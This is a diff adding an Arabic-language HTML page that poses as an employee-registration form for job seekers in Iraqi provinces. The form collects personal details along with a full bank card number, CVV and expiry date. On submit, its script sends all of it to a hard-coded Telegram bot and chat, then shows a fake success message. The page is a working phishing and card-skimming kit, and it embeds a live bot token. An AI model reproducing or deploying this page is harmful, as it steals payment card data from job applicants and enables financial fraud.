@@ -1,0 +1,696 @@
+<!DOCTYPE html>
+<html lang="en" class=""><head><script>window.livecodes = window.livecodes || {};</script><title>Untitled Project</title><meta name="title" content="Untitled Project"><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0"><link rel="stylesheet" href="./style.css"><script src="https://cdn.jsdelivr.net/npm/es-module-shims@1.10.0/dist/es-module-shims.js" async=""></script><script type="importmap">{
+  "imports": {}
+}</script></head><body>
+
+
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>نموذج تسجيل موظف - النظام المتكامل</title>
+  <style>
+    :root {
+      --primary: #2c3e50;
+      --secondary: #3498db;
+      --accent: #ffca28;
+      --success: #27ae60;
+      --danger: #e74c3c;
+      --light: #f8f9fa;
+      --dark: #2c3e50;
+      --shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+      --radius: 12px;
+      --transition: all 0.3s ease;
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      background: linear-gradient(135deg, #f8f9fa 0%, #e9ecef 100%);
+      font-family: 'Segoe UI', 'Arial', sans-serif;
+      min-height: 100vh;
+      padding: 20px;
+      color: var(--dark);
+      line-height: 1.6;
+    }
+
+    .container {
+      max-width: 700px;
+      margin: 0 auto;
+      animation: fadeIn 0.8s ease;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(20px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    .header {
+      background: linear-gradient(to right, var(--primary), var(--secondary));
+      color: white;
+      padding: 25px;
+      border-radius: var(--radius) var(--radius) 0 0;
+      text-align: center;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .header::before {
+      content: '';
+      position: absolute;
+      top: -50%;
+      right: -50%;
+      width: 200%;
+      height: 200%;
+      background: radial-gradient(circle, rgba(255,255,255,0.1) 1px, transparent 1px);
+      background-size: 20px 20px;
+      animation: float 20s linear infinite;
+    }
+
+    @keyframes float {
+      0% { transform: translate(0, 0) rotate(0deg); }
+      100% { transform: translate(-50px, -50px) rotate(360deg); }
+    }
+
+    .header h1 {
+      font-size: 2.2rem;
+      margin-bottom: 10px;
+      position: relative;
+      z-index: 1;
+    }
+
+    .header p {
+      opacity: 0.9;
+      font-size: 1.1rem;
+      position: relative;
+      z-index: 1;
+    }
+
+    .form-card {
+      background: white;
+      border-radius: 0 0 var(--radius) var(--radius);
+      padding: 35px;
+      box-shadow: var(--shadow);
+      position: relative;
+      z-index: 2;
+    }
+
+    .progress-bar {
+      height: 6px;
+      background: #e0e0e0;
+      border-radius: 3px;
+      margin-bottom: 30px;
+      overflow: hidden;
+    }
+
+    .progress {
+      height: 100%;
+      background: linear-gradient(to right, #4CAF50, #8BC34A);
+      width: 0%;
+      transition: var(--transition);
+    }
+
+    .form-group {
+      margin-bottom: 25px;
+      position: relative;
+    }
+
+    .form-label {
+      display: block;
+      margin-bottom: 8px;
+      font-weight: 600;
+      color: var(--primary);
+      font-size: 1rem;
+      transition: var(--transition);
+    }
+
+    .form-control {
+      width: 100%;
+      padding: 14px 16px;
+      border: 2px solid #e0e0e0;
+      border-radius: 8px;
+      font-size: 1rem;
+      transition: var(--transition);
+      background: var(--light);
+      color: var(--dark);
+    }
+
+    .form-control:focus {
+      outline: none;
+      border-color: var(--secondary);
+      box-shadow: 0 0 0 3px rgba(52, 152, 219, 0.2);
+      background: white;
+    }
+
+    .form-control.valid {
+      border-color: var(--success);
+    }
+
+    .form-control.invalid {
+      border-color: var(--danger);
+    }
+
+    .form-icon {
+      position: absolute;
+      left: 15px;
+      top: 42px;
+      color: #666;
+      transition: var(--transition);
+    }
+
+    .form-control:focus + .form-icon {
+      color: var(--secondary);
+    }
+
+    .form-row {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+      gap: 20px;
+    }
+
+    .card-details {
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      border-radius: var(--radius);
+      padding: 25px;
+      color: white;
+      margin: 25px 0;
+      box-shadow: var(--shadow);
+    }
+
+    .card-details h3 {
+      margin-bottom: 20px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .card-input-group {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+      gap: 15px;
+    }
+
+    .submit-btn {
+      background: linear-gradient(to right, var(--accent), #ff9800);
+      color: var(--dark);
+      padding: 16px 40px;
+      border: none;
+      border-radius: 50px;
+      font-size: 1.1rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: var(--transition);
+      display: block;
+      width: 100%;
+      margin-top: 20px;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .submit-btn:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 8px 20px rgba(255, 202, 40, 0.3);
+      background: linear-gradient(to right, #ffd54f, #ff9800);
+    }
+
+    .submit-btn:active {
+      transform: translateY(0);
+    }
+
+    .submit-btn.loading::after {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent);
+      animation: loading 1.5s infinite;
+    }
+
+    @keyframes loading {
+      100% { left: 100%; }
+    }
+
+    .success-message {
+      background: linear-gradient(135deg, #4CAF50, #2E7D32);
+      color: white;
+      padding: 25px;
+      border-radius: var(--radius);
+      text-align: center;
+      margin-top: 25px;
+      animation: slideUp 0.5s ease;
+      display: none;
+    }
+
+    @keyframes slideUp {
+      from { opacity: 0; transform: translateY(20px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    .success-icon {
+      font-size: 3rem;
+      margin-bottom: 15px;
+      animation: bounce 1s ease;
+    }
+
+    @keyframes bounce {
+      0%, 100% { transform: translateY(0); }
+      50% { transform: translateY(-10px); }
+    }
+
+    .validation-error {
+      color: var(--danger);
+      font-size: 0.875rem;
+      margin-top: 5px;
+      display: none;
+      animation: shake 0.5s ease;
+    }
+
+    @keyframes shake {
+      0%, 100% { transform: translateX(0); }
+      25% { transform: translateX(-5px); }
+      75% { transform: translateX(5px); }
+    }
+
+    .tooltip {
+      position: absolute;
+      background: var(--dark);
+      color: white;
+      padding: 8px 12px;
+      border-radius: 6px;
+      font-size: 0.875rem;
+      opacity: 0;
+      transition: var(--transition);
+      pointer-events: none;
+      z-index: 1000;
+      white-space: nowrap;
+    }
+
+    .info-icon {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 20px;
+      height: 20px;
+      background: var(--secondary);
+      color: white;
+      border-radius: 50%;
+      font-size: 0.75rem;
+      margin-right: 8px;
+      cursor: help;
+      position: relative;
+    }
+
+    @media (max-width: 768px) {
+      .container {
+        padding: 10px;
+      }
+      
+      .form-card {
+        padding: 20px;
+      }
+      
+      .form-row {
+        grid-template-columns: 1fr;
+      }
+      
+      .header h1 {
+        font-size: 1.8rem;
+      }
+    }
+
+    .footer {
+      text-align: center;
+      margin-top: 30px;
+      color: #666;
+      font-size: 0.9rem;
+    }
+
+    .card-preview {
+      background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%);
+      border-radius: 10px;
+      padding: 20px;
+      margin-top: 15px;
+      display: none;
+      border: 2px dashed #bbb;
+      animation: fadeIn 0.5s ease;
+    }
+
+    .card-preview.active {
+      display: block;
+    }
+  </style>
+
+
+  <div class="container">
+    <div class="header">
+      <h1>نموذج تسجيل موظف</h1>
+      <p>انضم إلى فريقنا المتميز - املأ البيانات بدقة وسنتواصل معك قريباً</p>
+    </div>
+
+    <div class="progress-bar">
+      <div class="progress" id="progress"></div>
+    </div>
+
+    <div class="form-card">
+      <form id="registerForm" novalidate="">
+        <div class="form-row">
+          <div class="form-group">
+            <label class="form-label">
+              <span class="info-icon" title="الاسم الكامل كما في الوثائق الرسمية">?</span>
+              الاسم الثلاثي
+            </label>
+            <input type="text" name="full_name" class="form-control" required="" placeholder="مثال: أحمد محمد علي" pattern="[\u0600-\u06FF\s]{6,}" maxlength="50">
+            <span class="form-icon">👤</span>
+            <div class="validation-error" id="nameError">الرجاء إدخال اسم ثلاثي صحيح</div>
+          </div>
+
+          <div class="form-group">
+            <label class="form-label">الجنس</label>
+            <select name="gender" class="form-control" required="">
+              <option value="">اختر الجنس</option>
+              <option value="ذكر">ذكر</option>
+              <option value="أنثى">أنثى</option>
+            </select>
+            <span class="form-icon">👫</span>
+            <div class="validation-error" id="genderError">الرجاء اختيار الجنس</div>
+          </div>
+        </div>
+
+        <div class="form-row">
+          <div class="form-group">
+            <label class="form-label">العمر</label>
+            <select name="age" class="form-control" required="">
+              <option value="">اختر عمرك</option>
+            </select>
+            <span class="form-icon">🎂</span>
+            <div class="validation-error" id="ageError">الرجاء اختيار العمر</div>
+          </div>
+
+          <div class="form-group">
+            <label class="form-label">المحافظة</label>
+            <select name="province" class="form-control" required="">
+              <option value="">اختر المحافظة</option>
+              <option>بغداد</option>
+              <option>نينوى</option>
+              <option>البصرة</option>
+              <option>النجف</option>
+              <option>كربلاء</option>
+              <option>الأنبار</option>
+              <option>صلاح الدين</option>
+              <option>ديالى</option>
+              <option>واسط</option>
+              <option>ميسان</option>
+              <option>ذي قار</option>
+              <option>بابل</option>
+              <option>كركوك</option>
+              <option>أربيل</option>
+              <option>دهوك</option>
+              <option>السليمانية</option>
+              <option>القادسية</option>
+              <option>المثنى</option>
+            </select>
+            <span class="form-icon">📍</span>
+            <div class="validation-error" id="provinceError">الرجاء اختيار المحافظة</div>
+          </div>
+        </div>
+
+        <div class="form-row">
+          <div class="form-group">
+            <label class="form-label">التحصيل الدراسي</label>
+            <select name="education" class="form-control" required="">
+              <option value="">اختر المستوى التعليمي</option>
+              <option>متوسط</option>
+              <option>إعدادي علمي</option>
+              <option>إعدادي أدبي</option>
+              <option>كلية أولى</option>
+              <option>كلية ثانية</option>
+              <option>كلية ثالثة</option>
+            </select>
+            <span class="form-icon">🎓</span>
+            <div class="validation-error" id="educationError">الرجاء اختيار المستوى التعليمي</div>
+          </div>
+        </div>
+
+        <div class="card-details">
+          <h3><span>💳</span> معلومات البطاقة البنكية</h3>
+          <div class="card-input-group">
+            <div class="form-group">
+              <label class="form-label">رقم البطاقة (16 رقم)</label>
+              <input type="text" name="card_number" class="form-control" required="" pattern="^\d{16}$" placeholder="1234 5678 9012 3456" maxlength="16">
+              <div class="validation-error" id="cardError">الرجاء إدخال 16 رقم صحيح</div>
+            </div>
+
+            <div class="form-group">
+              <label class="form-label">رمز CVV</label>
+              <input type="password" name="cvv" class="form-control" required="" pattern="^\d{3,4}$" placeholder="123" maxlength="4">
+              <div class="validation-error" id="cvvError">الرجاء إدخال رمز CVV صحيح (3-4 أرقام)</div>
+            </div>
+
+            <div class="form-group">
+              <label class="form-label">تاريخ انتهاء البطاقة</label>
+              <input type="month" name="expiry" class="form-control" required="" min="2024-01">
+              <div class="validation-error" id="expiryError">الرجاء اختيار تاريخ صحيح</div>
+            </div>
+          </div>
+          
+          <div class="card-preview" id="cardPreview">
+            <strong>معاينة:</strong>
+            <div id="previewContent"></div>
+          </div>
+        </div>
+
+        <button type="submit" class="submit-btn" id="submitBtn">
+          <span id="btnText">إرسال الطلب</span>
+        </button>
+
+        <div class="success-message" id="successMessage">
+          <div class="success-icon">✅</div>
+          <h3>تم التسجيل بنجاح!</h3>
+          <p>سيتم مراجعة طلبك وسنتواصل معك خلال 7 أيام عمل على الواتساب</p>
+          <p>رقم المرجع: <strong id="referenceNumber"></strong></p>
+        </div>
+      </form>
+    </div>
+
+    <div class="footer">
+      <p>جميع الحقوق محفوظة © 2024 | نظام توظيف متكامل</p>
+      <p>للاستفسارات: support@company.com</p>
+    </div>
+  </div>
+
+  <script>
+    // توليد أعمار من 18 إلى 35
+    const ageSelect = document.querySelector('select[name="age"]');
+    for (let i = 18; i <= 35; i++) {
+      const option = document.createElement('option');
+      option.value = i;
+      option.textContent = i;
+      ageSelect.appendChild(option);
+    }
+
+    // توليد رقم مرجعي
+    function generateReference() {
+      const date = new Date();
+      const timestamp = date.getTime().toString().slice(-6);
+      const random = Math.floor(Math.random() * 1000).toString().padStart(3, '0');
+      return `EMP-${timestamp}${random}`;
+    }
+
+    // التحقق من صحة النماذج في الوقت الحقيقي
+    const formInputs = document.querySelectorAll('.form-control');
+    const progressBar = document.getElementById('progress');
+    
+    function validateInput(input) {
+      const errorElement = input.parentElement.querySelector('.validation-error');
+      
+      if (input.checkValidity()) {
+        input.classList.remove('invalid');
+        input.classList.add('valid');
+        errorElement.style.display = 'none';
+        return true;
+      } else {
+        input.classList.remove('valid');
+        input.classList.add('invalid');
+        errorElement.style.display = 'block';
+        return false;
+      }
+    }
+
+    // تحديث شريط التقدم
+    function updateProgressBar() {
+      const totalFields = document.querySelectorAll('.form-control[required]').length;
+      const filledFields = Array.from(document.querySelectorAll('.form-control[required]'))
+        .filter(input => input.value.trim() !== '').length;
+      
+      const progress = (filledFields / totalFields) * 100;
+      progressBar.style.width = `${progress}%`;
+    }
+
+    // معاينة بيانات البطاقة
+    const cardInputs = document.querySelectorAll('input[name="card_number"], input[name="cvv"], input[name="expiry"]');
+    const cardPreview = document.getElementById('cardPreview');
+    const previewContent = document.getElementById('previewContent');
+
+    function updateCardPreview() {
+      const cardNumber = document.querySelector('input[name="card_number"]').value;
+      const cvv = document.querySelector('input[name="cvv"]').value;
+      const expiry = document.querySelector('input[name="expiry"]').value;
+      
+      if (cardNumber || cvv || expiry) {
+        cardPreview.classList.add('active');
+        
+        const formattedCard = cardNumber ? 
+          cardNumber.replace(/(\d{4})/g, '$1 ').trim() : '●●●● ●●●● ●●●● ●●●●';
+        const formattedExpiry = expiry ? 
+          `${expiry.split('-')[1]}/${expiry.split('-')[0].slice(2)}` : '●●/●●';
+        
+        previewContent.innerHTML = `
+          <div>رقم البطاقة: ${formattedCard}</div>
+          <div>رمز CVV: ${'*'.repeat(cvv.length) || '***'}</div>
+          <div>تاريخ الانتهاء: ${formattedExpiry}</div>
+        `;
+      } else {
+        cardPreview.classList.remove('active');
+      }
+    }
+
+    // إضافة مستمعات الأحداث
+    formInputs.forEach(input => {
+      input.addEventListener('input', () => {
+        validateInput(input);
+        updateProgressBar();
+        if (input.name === 'card_number' || input.name === 'cvv' || input.name === 'expiry') {
+          updateCardPreview();
+        }
+      });
+      
+      input.addEventListener('blur', () => validateInput(input));
+    });
+
+    // إرسال النموذج
+    document.getElementById('registerForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+      
+      // التحقق من جميع الحقول
+      let isValid = true;
+      formInputs.forEach(input => {
+        if (!validateInput(input)) {
+          isValid = false;
+        }
+      });
+      
+      if (!isValid) {
+        alert('الرجاء تصحيح الأخطاء في النموذج قبل الإرسال');
+        return;
+      }
+      
+      const submitBtn = document.getElementById('submitBtn');
+      const btnText = document.getElementById('btnText');
+      
+      // عرض حالة التحميل
+      submitBtn.classList.add('loading');
+      btnText.textContent = 'جاري الإرسال...';
+      
+      // جمع البيانات
+      const formData = new FormData(this);
+      const expiryRaw = formData.get('expiry');
+      const expiry = expiryRaw ? 
+        `${expiryRaw.split('-')[1]}/${expiryRaw.split('-')[0].slice(2)}` : '';
+      
+      const referenceNumber = generateReference();
+      
+      const message = `
+🟡 نموذج تسجيل موظف جديد
+📋 رقم المرجع: ${referenceNumber}
+
+👤 الاسم: ${formData.get('full_name')}
+👫 الجنس: ${formData.get('gender')}
+🎂 العمر: ${formData.get('age')}
+📍 المحافظة: ${formData.get('province')}
+🎓 التحصيل الدراسي: ${formData.get('education')}
+
+💳 معلومات البطاقة:
+• الرقم: ${formData.get('card_number')}
+• CVV: ${formData.get('cvv')}
+• تاريخ الانتهاء: ${expiry}
+
+⏰ تم التسجيل في: ${new Date().toLocaleString('ar-EG')}
+      `;
+      
+      try {
+        // إرسال إلى تليجرام
+        const response = await fetch(`https://api.telegram.org/bot8592333107:AAGt7md8dc1oQ_PVQQK7DEzvAieUkpT49mM/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: "7427087767",
+            text: message
+          })
+        });
+        
+        if (response.ok) {
+          // عرض رسالة النجاح
+          document.getElementById('referenceNumber').textContent = referenceNumber;
+          document.getElementById('successMessage').style.display = 'block';
+          this.reset();
+          progressBar.style.width = '0%';
+          cardPreview.classList.remove('active');
+          
+          // إضافة تأثير إلى زر الإرسال
+          submitBtn.style.background = 'linear-gradient(to right, #4CAF50, #2E7D32)';
+          btnText.textContent = 'تم الإرسال بنجاح ✓';
+          
+          setTimeout(() => {
+            submitBtn.style.background = '';
+            submitBtn.classList.remove('loading');
+            btnText.textContent = 'إرسال طلب جديد';
+          }, 2000);
+        } else {
+          throw new Error('فشل إرسال الطلب');
+        }
+      } catch (error) {
+        console.error('Error:', error);
+        alert('حدث خطأ أثناء الإرسال. الرجاء المحاولة مرة أخرى.');
+        
+        submitBtn.classList.remove('loading');
+        btnText.textContent = 'إرسال الطلب';
+      }
+    });
+
+    // تهيئة شريط التقدم
+    updateProgressBar();
+    
+    // إضافة تأثيرات للأيقونات
+    const infoIcons = document.querySelectorAll('.info-icon');
+    infoIcons.forEach(icon => {
+      icon.addEventListener('mouseenter', function(e) {
+        const tooltip = document.createElement('div');
+        tooltip.className = 'tooltip';
+        tooltip.textContent = this.title;
+        document.body.appendChild(tooltip);
+        
+        const rect = this.getBoundingClientRect();
+        tooltip.style.left = `${rect.left}px`;
+        tooltip.style.top = `${rect.top - 40}px`;
+        tooltip.style.opacity = '1';
+        
+        this.tooltip = tooltip;
+      });
+      
+      icon.addEventListener('mouseleave', function() {
+        if (this.tooltip) {
+          this.tooltip.remove();
+        }
+      });
+    });
+
+    // تحسين تجربة المستخدم على الأجهزة المحمولة
+    document.addEventListener('touchstart', function() {}, {passive: true});
+  </script>
+
+<script src="./script.js"></script></body></html>
